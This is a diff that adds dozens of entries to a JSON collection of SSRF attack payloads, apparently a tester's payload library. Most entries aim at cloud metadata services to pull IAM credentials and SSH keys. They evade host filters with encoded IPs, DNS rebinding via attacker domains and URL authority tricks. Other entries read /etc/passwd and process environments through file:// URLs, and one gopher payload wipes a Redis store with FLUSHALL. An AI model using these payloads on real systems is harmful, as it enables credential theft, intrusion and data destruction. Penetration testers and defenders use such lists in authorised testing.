@@ -138,5 +138,625 @@
     "encoding": "none",
     "expected_signal": "fetcher follows collaborator redirect into internal target",
     "verify": "replace host with your redirector; confirm internal response marker"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://169.254.169.254/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://2852039166/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://0xA9FEA9FE/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://169.254.169.254.nip.io/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://0251.0376.0251.0376/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_1?fileurl=http://169.254.169.254/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://[::ffff:169.254.169.254]/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://[::ffff:a9fe:a9fe]/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://169.254.169.254./latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://[0:0:0:0:0:ffff:169.254.169.254]/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://%5B::ffff:169.254.169.254%5D/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "url",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://%5B::ffff:a9fe:a9fe%5D/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "url",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://%5B0:0:0:0:0:ffff:169.254.169.254%5D/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "url",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_4?fileurl=http://169.254.169.254/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "server-side URL fetch",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_4?fileurl=http://2852039166/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "server-side URL fetch",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_4?fileurl=http://0xa9fea9fe/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_4?fileurl=http://169.254.169.254.nip.io/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_2?fileurl=http://169.254.169.254/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "cloud metadata fetch (host/IP filtering evasion)",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_3?fileurl=http://0xa9fea9fe/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "server-side URL fetch",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_1?fileurl=http://2852039166/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "server-side URL fetch",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_1?fileurl=http://0xa9fea9fe/latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_1?fileurl=http://169.254.169.254./latest/meta-data/iam/security-credentials/role-sasanlabs",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "url fetch parameter",
+    "tech": "java/spring",
+    "waf": "filter-evasion",
+    "payload": "/VulnerableApp/SSRFVulnerability/LEVEL_1?fileurl=http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Decimal IP encoding (127.0.0.1 = 2130706433)\nhttp://2130706433/admin\n\n# Octal IP encoding\nhttp://0177.0.0.1/admin\nhttp://0177.0000.0000.0001/admin\n\n# Hexadecimal IP encoding\nhttp://0x7f.0x0.0x0.0x1/admin\nhttp://0x7f000001/admin\n\n# Mixed encoding\nhttp://0x7f.0.0.1/admin\nhttp://127.0.1/admin\nhttp://127.1/admin\n\n# IPv6 localhost variants\nhttp://[::1]/admin\nhttp://[0:0:0:0:0:0:0:1]/admin\nhttp://[::ffff:127.0.0.1]/admin\n\n# AWS metadata with encoding\nhttp://169.254.169.254.xip.io/latest/meta-data/\nhttp://[::ffff:169.254.169.254]/latest/meta-data/\nhttp://0xa9fea9fe/latest/meta-data/\n\n# DNS rebinding setup\nhttp://attacker-controlled-dns.com/  (resolves to 127.0.0.1)\n\n# URL authority confusion\nhttp://evil.com@127.0.0.1/admin\nhttp://127.0.0.1#@evil.com/admin",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "First query:  evil.attacker.com -> 203.0.113.50 (public IP, passes validation)\nSecond query: evil.attacker.com -> 169.254.169.254 (AWS metadata, bypasses check)",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# URL with credentials to bypass host extraction\nhttp://api.partner.com@169.254.169.254/latest/meta-data/\n\n# Encoded characters bypass\nhttp://169.254.169.254#@api.partner.com/\n\n# IPv6 bracket tricks\nhttp://[::ffff:169.254.169.254]/\n\n# DNS rebinding setup domain\nhttp://api.partner.com.attacker-rebind.com/\n\n# Decimal IP notation\nhttp://2852039166/  (equals 169.254.169.254)\n\n# Octal IP notation\nhttp://0251.0376.0251.0376/",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://2130706433/",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Attacker sets up DNS server for evil.attacker.com:\n- First query (validation): Returns 8.8.8.8 (safe public IP)\n- Second query (actual request): Returns 169.254.169.254 (AWS metadata)\n\nPOST /webhook\n{\"url\": \"http://evil.attacker.com/latest/meta-data/iam/security-credentials/\"}",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "push graphic-context\nviewbox 0 0 640 480\nimage over 0,0 0,0 'http://169.254.169.254/latest/meta-data/iam/security-credentials/admin'\npop graphic-context",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "file:///proc/self/environ",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "const express = require('express');\nconst axios = require('axios');\nconst { URL } = require('url');\n\nconst app = express();\napp.use(express.json());\n\nconst BLOCKED_HOSTS = ['localhost', '127.0.0.1', '169.254.169.254', '0.0.0.0'];\n\napp.post('/webhook/fetch', async (req, res) => {\n  const { url } = req.body;\n\n  try {\n    // VULNERABLE: Simple URL parsing for validation\n    const parsedUrl = new URL(url);\n    const hostname = parsedUrl.hostname.toLowerCase();\n\n    // Check against blocklist\n    if (BLOCKED_HOSTS.includes(hostname)) {\n      return res.status(400).json({ error: 'Blocked host' });\n    }\n\n    // Check for private IP ranges (incomplete!)\n    if (hostname.startsWith('192.168.') || hostname.startsWith('10.')) {\n      return res.status(400).json({ error: 'Private IP not allowed' });\n    }\n\n    // Fetch the URL - parser may interpret differently!\n    const response = await axios.get(url, { timeout: 5000 });\n    res.json({ data: response.data });\n\n  } catch (error) {\n    res.status(500).json({ error: 'Failed to fetch URL' });\n  }\n});\n\napp.listen(3000);",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# IPv6 localhost bypass\nhttp://[::1]/admin\nhttp://[0:0:0:0:0:0:0:1]/admin\n\n# Decimal/Octal IP encoding (127.0.0.1)\nhttp://2130706433/           # Decimal\nhttp://0x7f000001/           # Hexadecimal\nhttp://017700000001/         # Octal\nhttp://127.1/                # Shortened\n\n# AWS metadata with URL tricks\nhttp://169.254.169.254.xip.io/latest/meta-data/\nhttp://metadata.google.internal/\n\n# DNS rebinding setup\nhttp://attacker-rebind.com/  # Resolves to 169.254.169.254\n\n# URL authority confusion\nhttp://legitimate.com@127.0.0.1/\nhttp://127.0.0.1#@legitimate.com/\nhttp://legitimate.com:password@127.0.0.1/\n\n# Protocol smuggling\ngopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aFLUSHALL",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "file:///etc/passwd",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "file:///etc/passwd%00",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Attacker setup:\n1. Register domain: evil-rebind.attacker.com\n2. Configure DNS with low TTL (1 second)\n3. First query returns: 1.2.3.4 (passes validation)\n4. Subsequent queries return: 169.254.169.254 (AWS metadata)\n\nPayload URL: https://evil-rebind.attacker.com/latest/meta-data/iam/security-credentials/\n\nResult: Server fetches AWS IAM credentials from metadata service",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://%31%32%37.%30.%30.%31/%2E%2E/%2e%2e/%2E%2e/etc/passwd",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# URL with credentials bypass - parse_url extracts 'google.com' as host\nhttp://127.0.0.1@google.com\n\n# Decimal IP encoding (2130706433 = 127.0.0.1)\nhttp://2130706433/\n\n# Octal encoding\nhttp://0177.0.0.1/\n\n# Hex encoding\nhttp://0x7f.0x0.0x0.0x1/\n\n# IPv6 localhost\nhttp://[::1]/\nhttp://[0:0:0:0:0:0:0:1]/\n\n# AWS metadata with bypass\nhttp://169.254.169.254.xip.io/latest/meta-data/\n\n# DNS rebinding setup\nhttp://make-169.254.169.254-rebind.1u.ms/\n\n# URL fragment confusion\nhttp://evil.com#@169.254.169.254/\n\n# Backslash confusion (PHP vs cURL difference)\nhttp://evil.com\\@169.254.169.254/",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "exiftool -ImageDescription='http://169.254.169.254/latest/meta-data/' malicious.jpg",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://169.254.169.254/latest/meta-data/",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://127.0.0.1/%2e%2e/%2e%2e%2e/%2e%2e/%2e%2e/etc/passwd",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "smb://127.0.0.1/../../../../Windows/System32/drivers/etc/hosts",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"server_url\": \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\",\n  \"api_key\": \"stolen_key\",\n  \"max_retries\": 999999999999999999999999999,\n  \"settings\": {\n    \"nested\": {\"deeply\": {\"nested\": {\"attack\": {\"causing\": {\"stack\": {\"overflow\": \"...(repeated 10000 times)...\"}}}}}}}\n  },\n  \"plugins\": [{\"repeat\": \"A\".repeat(1000000000)}]\n}",
+    "encoding": "json",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://%31%32%37.%30.%30.%31%2F%2E%2E%2F%2E%2E%2Fetc/passwd",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# URL-based SSRF to AWS metadata\nPOST /api/upload-from-url\n{\"imageUrl\": \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\"}\n\n# SSRF to internal services\n{\"imageUrl\": \"http://localhost:6379/INFO\"}\n{\"imageUrl\": \"http://internal-admin.corp:8080/api/users\"}",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# URL with credentials section bypassing host check\nhttp://google.com@127.0.0.1/\n\n# IPv6 localhost representation\nhttp://[::1]/\nhttp://[0:0:0:0:0:0:0:1]/\n\n# Decimal IP encoding (127.0.0.1 = 2130706433)\nhttp://2130706433/\n\n# Octal encoding\nhttp://0177.0.0.1/\n\n# Mixed encoding for AWS metadata\nhttp://169.254.169.254.xip.io/latest/meta-data/\n\n# URL with port confusion\nhttp://127.0.0.1:80@external.com/\n\n# Double URL encoding\nhttp://127.0.0.1%252f\n\n# DNS rebinding preparation\nhttp://attacker-controlled-domain.com/  # Resolves to 127.0.0.1",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://127.0.0.1/../../../../etc/passwd",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Bypass using decimal IP notation\nhttp://2130706433/admin  # Equals 127.0.0.1\n\n# Bypass using IPv6\nhttp://[::1]/admin\nhttp://[0:0:0:0:0:0:0:1]/admin\n\n# Bypass using URL encoding\nhttp://127.0.0.1%00@evil.com/\nhttp://evil.com@127.0.0.1/\n\n# Bypass using DNS rebinding\nhttp://spoofed.burpcollaborator.net/  # Resolves to 127.0.0.1\n\n# AWS metadata service bypass\nhttp://169.254.169.254.xip.io/latest/meta-data/iam/security-credentials/\nhttp://[::ffff:169.254.169.254]/latest/meta-data/\nhttp://169.254.169.254:80/latest/meta-data/\n\n# Alternative representations of 169.254.169.254\nhttp://2852039166/  # Decimal notation\nhttp://0xA9FEA9FE/  # Hex notation",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "hetzner-cloud",
+    "waf": "none",
+    "payload": "http://169.254.169.254/hetzner/v1/metadata\nhttp://169.254.169.254/hetzner/v1/metadata/hostname\nhttp://169.254.169.254/hetzner/v1/metadata/instance-id\nhttp://169.254.169.254/hetzner/v1/metadata/public-ipv4\nhttp://169.254.169.254/hetzner/v1/metadata/private-networks\nhttp://169.254.169.254/hetzner/v1/metadata/availability-zone\nhttp://169.254.169.254/hetzner/v1/metadata/region",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "gcp",
+    "waf": "none",
+    "payload": "http://169.254.169.254/computeMetadata/v1/\nhttp://metadata.google.internal/computeMetadata/v1/\nhttp://metadata/computeMetadata/v1/\nhttp://metadata.google.internal/computeMetadata/v1/instance/hostname\nhttp://metadata.google.internal/computeMetadata/v1/instance/id\nhttp://metadata.google.internal/computeMetadata/v1/project/project-id",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
+    "bug_class": "ssrf",
+    "context": "SSRF metadata/internal-host obfuscation",
+    "tech": "gcp",
+    "waf": "none",
+    "payload": "gopher://metadata.google.internal:80/xGET%20/computeMetadata/v1/instance/attributes/ssh-keys%20HTTP%2f%31%2e%31%0AHost:%20metadata.google.internal%0AAccept:%20%2a%2f%2a%0aMetadata-Flavor:%20Google%0d%0a",
+    "encoding": "none",
+    "expected_signal": "metadata or internal resource retrieved where direct access fails",
+    "verify": "compare direct loopback/metadata baseline vs obfuscated-host request; log exact bytes and response; out-of-band sink when blind"
+  },
+  {
